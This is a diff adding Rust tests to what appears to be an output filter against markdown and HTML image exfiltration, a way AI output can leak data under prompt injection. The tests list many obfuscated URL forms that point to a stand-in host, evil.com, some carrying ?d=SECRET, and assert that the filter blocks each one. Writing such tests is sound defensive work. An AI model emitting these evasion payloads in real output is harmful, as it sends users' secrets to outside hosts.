@@ -114,6 +114,68 @@ fn exfil_new_forms_blocked_in_every_chunking() {
     }
 }
 
+/// RSP-5: URL forms a browser (WHATWG parser after HTML entity decoding)
+/// reads as an external host.
+#[test]
+fn exfil_whatwg_url_forms_blocked_in_every_chunking() {
+    let f = exfil_block();
+    let cases = [
+        r#"<img src="\\evil.com\x?d=1">"#,
+        r#"<img src="/\evil.com/x">"#,
+        r"![x](https:\\evil.com/x)",
+        "![x](https:/evil.com/x)",
+        "![x](https:evil.com/x)",
+        "![x](HTTPS:///evil.com/x)",
+        "<img src=\"ht\ttps://evil.com/x\">",
+        "<img src=\"ht\ntps://evil.com/x\">",
+        "<img src=\"&#104;ttps://evil.com/x\">",
+        "![x](&#104;ttps://evil.com/x)",
+        "<img src=\"https&colon;//evil.com/x\">",
+        "<img src=\"https:&#x2F;&#x2F;evil.com\">",
+        "<img src=\"&#x68;&#x74;&#x74;&#x70;&#x73;&#x3a;&#x2f;&#x2f;evil.com/x\">",
+        r"![x](https://evil.com\.corp.local/x?d=SECRET)",
+        r#"<img src="https://evil.com\.corp.local/x?d=SECRET">"#,
+        "![x](https://evil.com%5C.corp.local/x?d=SECRET)",
+        r"[data](https:\\evil.com/?d=secret)",
+        "![a][r]\n\n[r]: \\\\evil.com/x",
+        "![a][r]\n\n[r]: https:evil.com/x",
+        r#"<div style="background:url(https:\\evil.com/x)">x</div>"#,
+        "<style>@import 'https:/evil.com/x.css';</style>",
+        "<video poster=\"blob:https://evil.com/x\"></video>",
+        "<img src=\"cid:part1\">",
+        "<img srcset=\"a.png 1x, \\\\evil.com/b.png 2x\">",
+    ];
+    for s in cases {
+        let r = run_all(&f, s);
+        assert!(r.blocked, "not blocked: {s:?}");
+        assert!(has(&r, &Category::MarkdownExfil), "{s:?}");
+    }
+}
+
+#[test]
+fn exfil_relative_and_allowed_forms_untouched() {
+    let f = exfil_block();
+    let cases = [
+        "![logo](images/logo.png) 끝",
+        "![x](/static/a.png?v=3)",
+        "![x](#frag)",
+        "![x](data:image/png;base64,iVBORw0KGgo=)",
+        "<img src=\"./a.png\"> <img src=\"https://img.corp.local/a.png?x=1\">",
+        r"![x](https://img.corp.local\x.png)",
+        "<img src=\"&#47;static&#47;a.png\">",
+        "<a href=\"mailto:help@example.com\">mail</a>",
+        "[guide](docs/guide.md) and [ref][r]\n\n[r]: ./docs/readme.md\n",
+        "[주의]: 이 값은 바뀔 수 있습니다\n",
+        "<img src=\"{{ avatar_url }}\"> <img src=\"C:\\images\\a.png\">",
+        "<div style=\"fill:url(#grad)\">x</div>",
+    ];
+    for s in cases {
+        let r = run_all(&f, s);
+        assert!(!r.blocked, "wrongly blocked: {s:?} {:?}", r.findings);
+        assert_eq!(r.text, s, "text changed");
+    }
+}
+
 #[test]
 fn exfil_benign_untouched_in_every_chunking() {
     let f = exfil_block();
